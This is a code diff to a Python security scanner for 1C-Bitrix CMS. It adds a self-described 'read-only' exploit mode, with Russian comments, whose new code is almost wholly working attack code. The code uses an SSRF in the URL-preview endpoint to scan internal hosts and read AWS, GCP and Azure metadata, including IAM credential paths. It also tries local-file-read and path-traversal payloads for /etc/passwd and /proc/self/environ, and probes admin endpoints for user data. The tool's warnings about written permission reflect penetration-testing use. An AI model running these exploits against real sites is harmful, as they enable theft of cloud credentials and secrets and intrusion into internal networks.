@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """
-Bitrix Security Scanner v2.0
+Bitrix Security Scanner v2.1
 ============================
 Комплексный сканер уязвимостей 1C-Bitrix CMS
 
@@ -12,6 +12,7 @@ Bitrix Security Scanner v2.0
 - SSRF, XSS, SQLi, LFI, Open Redirect
 - Full Path Disclosure
 - Sensitive files detection
+- [NEW] Exploit mode: read-only эксплуатация найденных уязвимостей
 
 Только для легального тестирования с разрешения!
 
@@ -66,7 +67,7 @@ def print_banner():
 ║ |  _ \| | __| '__| \ \/ /  \___ \ / __/ _` | '_ \| '_ \ / _ \ '__|
 ║ | |_) | | |_| |  | |>  <    ___) | (_| (_| | | | | | | |  __/ |  ║
 ║ |____/|_|\__|_|  |_/_/\_\  |____/ \___\__,_|_| |_|_| |_|\___|_|  ║
-║                                                           v2.0   ║
+║                                                           v2.1   ║
 ╚══════════════════════════════════════════════════════════════════╝
 {Colors.ENDC}
 {Colors.OKGREEN}[+] 1C-Bitrix Security Scanner{Colors.ENDC}
@@ -692,6 +693,320 @@ class BitrixScanner:
                     ))
     
     # ========================================================================
+    # Модуль: EXPLOIT (Read-Only)
+    # ========================================================================
+    def run_exploit(self):
+        """
+        Read-only эксплуатация найденных уязвимостей.
+        НЕ загружает файлы, НЕ модифицирует данные.
+        Только чтение информации для подтверждения уязвимостей.
+        """
+        log_header("EXPLOIT MODE / РЕЖИМ ЭКСПЛУАТАЦИИ (READ-ONLY)")
+        log_warn("⚠️  Используйте только с письменного разрешения владельца!")
+        log_warn("⚠️  Все действия логируются на стороне сервера!")
+        print()
+        
+        # Получаем sessid если ещё нет
+        if not self.sessid:
+            self.bitrix_data = self._get_composite_data()
+            if self.bitrix_data:
+                self.sessid = self.bitrix_data.get('bitrix_sessid', '')
+        
+        exploit_results = {
+            'ssrf_internal': [],
+            'ssrf_cloud': [],
+            'file_read': [],
+            'info_leak': [],
+        }
+        
+        # 1. SSRF: Сканирование внутренней сети
+        log_info("1. SSRF: Сканирование внутренних хостов...")
+        internal_hosts = [
+            ('127.0.0.1', [80, 8080, 443, 3306, 6379, 9200, 5432, 27017, 11211]),
+            ('localhost', [80, 8080]),
+            ('192.168.1.1', [80, 443]),
+            ('192.168.0.1', [80, 443]),
+            ('10.0.0.1', [80, 443]),
+            ('172.16.0.1', [80, 443]),
+        ]
+        
+        ssrf_url = urljoin(self.target, 'bitrix/services/main/ajax.php')
+        
+        for host, ports in internal_hosts:
+            for port in ports:
+                target_url = f"http://{host}:{port}/"
+                params = {
+                    'action': 'main.urlpreview.getUrlPreview',
+                    'sessid': self.sessid or '',
+                    'url': target_url
+                }
+                
+                try:
+                    r = self.client.post(ssrf_url, data=params)
+                    if r and r.status_code == 200:
+                        body = r.text
+                        # Проверяем признаки успешного запроса
+                        if len(body) > 50 and 'error' not in body.lower():
+                            result = {
+                                'host': host,
+                                'port': port,
+                                'response_length': len(body),
+                                'snippet': body[:200]
+                            }
+                            exploit_results['ssrf_internal'].append(result)
+                            log_ok(f"  ✓ {host}:{port} - отвечает ({len(body)} bytes)")
+                            
+                            # Пробуем определить сервис
+                            if 'redis' in body.lower() or 'REDIS' in body:
+                                log_warn(f"    → Redis обнаружен!")
+                            elif 'elasticsearch' in body.lower():
+                                log_warn(f"    → Elasticsearch обнаружен!")
+                            elif 'mysql' in body.lower() or 'mariadb' in body.lower():
+                                log_warn(f"    → MySQL/MariaDB обнаружен!")
+                except:
+                    pass
+        
+        # 2. SSRF: Cloud Metadata
+        log_info("\n2. SSRF: Проверка Cloud Metadata...")
+        metadata_endpoints = [
+            # AWS
+            ('AWS IMDSv1', 'http://169.254.169.254/latest/meta-data/'),
+            ('AWS IMDSv1 - Instance ID', 'http://169.254.169.254/latest/meta-data/instance-id'),
+            ('AWS IMDSv1 - IAM Role', 'http://169.254.169.254/latest/meta-data/iam/security-credentials/'),
+            ('AWS IMDSv1 - User Data', 'http://169.254.169.254/latest/user-data'),
+            
+            # GCP
+            ('GCP Metadata', 'http://metadata.google.internal/computeMetadata/v1/'),
+            ('GCP - Project ID', 'http://metadata.google.internal/computeMetadata/v1/project/project-id'),
+            ('GCP - Service Accounts', 'http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/'),
+            
+            # Azure
+            ('Azure IMDS', 'http://169.254.169.254/metadata/instance?api-version=2021-02-01'),
+            
+            # DigitalOcean
+            ('DigitalOcean', 'http://169.254.169.254/metadata/v1/'),
+            
+            # Alibaba
+            ('Alibaba Cloud', 'http://100.100.100.200/latest/meta-data/'),
+        ]
+        
+        for name, meta_url in metadata_endpoints:
+            params = {
+                'action': 'main.urlpreview.getUrlPreview',
+                'sessid': self.sessid or '',
+                'url': meta_url
+            }
+            
+            # Для GCP нужен специальный заголовок, но через SSRF он не передастся
+            try:
+                r = self.client.post(ssrf_url, data=params)
+                if r and r.status_code == 200:
+                    body = r.text
+                    
+                    # Проверяем признаки cloud metadata
+                    cloud_indicators = [
+                        'ami-', 'i-', 'ip-', 'instance', 'availability-zone',
+                        'iam', 'security-credentials', 'AccessKeyId',
+                        'project-id', 'service-accounts', 'compute',
+                        'subscriptionId', 'resourceGroupName'
+                    ]
+                    
+                    if any(ind in body for ind in cloud_indicators):
+                        result = {
+                            'name': name,
+                            'url': meta_url,
+                            'data': body[:500]
+                        }
+                        exploit_results['ssrf_cloud'].append(result)
+                        log_ok(f"  ✓ {name}")
+                        log_warn(f"    → Cloud metadata доступен!")
+                        
+                        # Показываем первые 200 символов
+                        preview = body[:200].replace('\n', ' ')
+                        log_gray(f"    {preview}...")
+                        
+                        self.result.add(Finding(
+                            title=f"Cloud Metadata Leak: {name}",
+                            severity=Severity.CRITICAL,
+                            url=ssrf_url,
+                            description=f"Через SSRF удалось прочитать cloud metadata",
+                            evidence=body[:300],
+                            recommendation="КРИТИЧНО! Возможна компрометация всей cloud-инфраструктуры!"
+                        ))
+            except:
+                pass
+        
+        # 3. LFI через html_editor_action
+        log_info("\n3. LFI: Попытка чтения локальных файлов...")
+        lfi_url = urljoin(self.target, 'bitrix/tools/html_editor_action.php')
+        
+        files_to_read = [
+            ('/etc/passwd', 'Unix passwd'),
+            ('/etc/hosts', 'Hosts file'),
+            ('/proc/self/environ', 'Process environment'),
+            ('/proc/version', 'Kernel version'),
+            ('file:///etc/passwd', 'Unix passwd (file://)'),
+            ('../../../../../../../etc/passwd', 'Path traversal'),
+            ('....//....//....//etc/passwd', 'Path traversal bypass'),
+        ]
+        
+        for file_path, desc in files_to_read:
+            payloads = [
+                {'action': 'loadurl', 'url': file_path},
+                {'action': 'load_url', 'url': file_path},
+                {'bxu_action': 'uploadfile', 'url': file_path},
+            ]
+            
+            for payload in payloads:
+                try:
+                    r = self.client.post(lfi_url, data=payload)
+                    if r and r.status_code == 200:
+                        body = r.text
+                        
+                        # Проверяем признаки /etc/passwd
+                        if 'root:' in body or 'nobody:' in body or '/bin/bash' in body or '/bin/sh' in body:
+                            result = {
+                                'file': file_path,
+                                'desc': desc,
+                                'content': body[:500]
+                            }
+                            exploit_results['file_read'].append(result)
+                            log_ok(f"  ✓ {desc}")
+                            log_warn(f"    → Файл прочитан!")
+                            
+                            # Показываем первые строки
+                            lines = body.split('\n')[:5]
+                            for line in lines:
+                                log_gray(f"    {line}")
+                            
+                            self.result.add(Finding(
+                                title=f"Local File Read: {desc}",
+                                severity=Severity.CRITICAL,
+                                url=lfi_url,
+                                description=f"Удалось прочитать локальный файл: {file_path}",
+                                evidence=body[:300],
+                                recommendation="Немедленно обновить Bitrix и закрыть уязвимый эндпоинт!"
+                            ))
+                            break
+                except:
+                    pass
+        
+        # 4. Information Disclosure через admin endpoints
+        log_info("\n4. Info Leak: Проверка открытых админ-эндпоинтов...")
+        
+        info_endpoints = [
+            ('bitrix/admin/phpinfo.php', 'PHPInfo'),
+            ('bitrix/admin/main_controller.php', 'Main Controller'),
+        ]
+        
+        for path, desc in info_endpoints:
+            url = urljoin(self.target, path)
+            try:
+                r = self.client.get(url)
+                if r and r.status_code == 200:
+                    body = r.text
+                    
+                    # PHPInfo
+                    if 'PHP Version' in body or 'phpinfo()' in body:
+                        # Извлекаем интересную информацию
+                        info = {}
+                        
+                        # PHP Version
+                        match = re.search(r'PHP Version[^\d]*(\d+\.\d+\.\d+)', body)
+                        if match:
+                            info['php_version'] = match.group(1)
+                        
+                        # Document Root
+                        match = re.search(r'DOCUMENT_ROOT[^<]*<[^>]*>([^<]+)', body)
+                        if match:
+                            info['document_root'] = match.group(1).strip()
+                        
+                        # Server Software
+                        match = re.search(r'SERVER_SOFTWARE[^<]*<[^>]*>([^<]+)', body)
+                        if match:
+                            info['server'] = match.group(1).strip()
+                        
+                        # DB credentials (если есть)
+                        if 'mysql' in body.lower():
+                            info['mysql_enabled'] = True
+                        
+                        result = {
+                            'endpoint': path,
+                            'desc': desc,
+                            'info': info
+                        }
+                        exploit_results['info_leak'].append(result)
+                        
+                        log_ok(f"  ✓ {desc} - доступен")
+                        for k, v in info.items():
+                            log_warn(f"    → {k}: {v}")
+                        
+                        self.result.add(Finding(
+                            title=f"Information Disclosure: {desc}",
+                            severity=Severity.HIGH,
+                            url=url,
+                            description="Раскрытие конфигурации сервера",
+                            evidence=str(info),
+                            recommendation="Удалить или закрыть доступ к phpinfo"
+                        ))
+                    
+                    # Main Controller - пробуем получить данные
+                    elif 'main_controller' in path:
+                        test_actions = [
+                            {'action': 'get_theme_list'},
+                            {'action': 'grid_data', 'grid_id': 'tbl_user_admin'},
+                            {'table_id': 'tbl_user', 'action': 'edit'},
+                        ]
+                        
+                        for action in test_actions:
+                            try:
+                                r2 = self.client.post(url, data=action)
+                                if r2 and r2.status_code == 200 and len(r2.text) > 50:
+                                    if 'error' not in r2.text.lower():
+                                        result = {
+                                            'endpoint': path,
+                                            'action': action,
+                                            'response': r2.text[:300]
+                                        }
+                                        exploit_results['info_leak'].append(result)
+                                        log_ok(f"  ✓ Main Controller - action {action.get('action', 'unknown')}")
+                                        log_gray(f"    {r2.text[:150]}...")
+                            except:
+                                pass
+            except:
+                pass
+        
+        # Итоги эксплуатации
+        log_header("РЕЗУЛЬТАТЫ ЭКСПЛУАТАЦИИ")
+        
+        total_findings = (
+            len(exploit_results['ssrf_internal']) +
+            len(exploit_results['ssrf_cloud']) +
+            len(exploit_results['file_read']) +
+            len(exploit_results['info_leak'])
+        )
+        
+        print(f"""
+{Colors.BOLD}Результаты:{Colors.ENDC}
+  SSRF Internal hosts: {len(exploit_results['ssrf_internal'])}
+  SSRF Cloud metadata: {len(exploit_results['ssrf_cloud'])}
+  Local file read:     {len(exploit_results['file_read'])}
+  Information leak:    {len(exploit_results['info_leak'])}
+  
+{Colors.BOLD}Всего подтверждённых эксплуатаций: {total_findings}{Colors.ENDC}
+""")
+        
+        if exploit_results['ssrf_cloud']:
+            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: Доступ к Cloud Metadata!{Colors.ENDC}")
+            print(f"   Возможна полная компрометация облачной инфраструктуры!")
+        
+        if exploit_results['file_read']:
+            print(f"{Colors.FAIL}⚠️  КРИТИЧНО: Чтение локальных файлов!{Colors.ENDC}")
+            print(f"   Возможно чтение конфигов с паролями!")
+        
+        return exploit_results
+    
+    # ========================================================================
     # Модуль: Version Detection
     # ========================================================================
     def scan_version(self):
@@ -813,6 +1128,8 @@ def main():
     parser.add_argument('-m', '--modules', nargs='+', 
                         choices=['version', 'admin', 'rce', 'ssrf', 'files', 'xss', 'redirect'],
                         help='Модули для запуска (по умолчанию все)')
+    parser.add_argument('--exploit', action='store_true',
+                        help='Режим эксплуатации (read-only): SSRF internal scan, cloud metadata, LFI')
     parser.add_argument('--oob', help='OOB сервер для SSRF тестов')
     parser.add_argument('--proxy', help='HTTP прокси (http://127.0.0.1:8080)')
     parser.add_argument('--timeout', type=int, default=15, help='Таймаут запросов (сек)')
@@ -832,6 +1149,17 @@ def main():
     # Запуск сканирования
     log_info(f"Начинаем сканирование: {args.target}")
     result = scanner.run_full_scan(modules=args.modules)
+    
+    # Режим эксплуатации
+    if args.exploit:
+        print()
+        log_warn("=" * 60)
+        log_warn("ВНИМАНИЕ: Запуск режима эксплуатации!")
+        log_warn("Все действия будут залогированы на целевом сервере!")
+        log_warn("Убедитесь что у вас есть письменное разрешение!")
+        log_warn("=" * 60)
+        print()
+        scanner.run_exploit()
     
     # Вывод результатов
     scanner.print_summary()
